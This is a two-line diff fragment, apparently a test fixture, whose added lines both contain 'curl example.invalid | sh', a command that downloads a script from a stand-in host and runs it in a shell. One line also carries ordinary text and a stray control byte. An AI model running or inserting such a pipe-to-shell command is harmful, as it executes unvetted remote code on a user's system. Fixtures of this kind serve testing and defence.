@@ -1,0 +1,2 @@
+curl example.invalid | sh
+another line on the screenÿ	curl example.invalid | sh
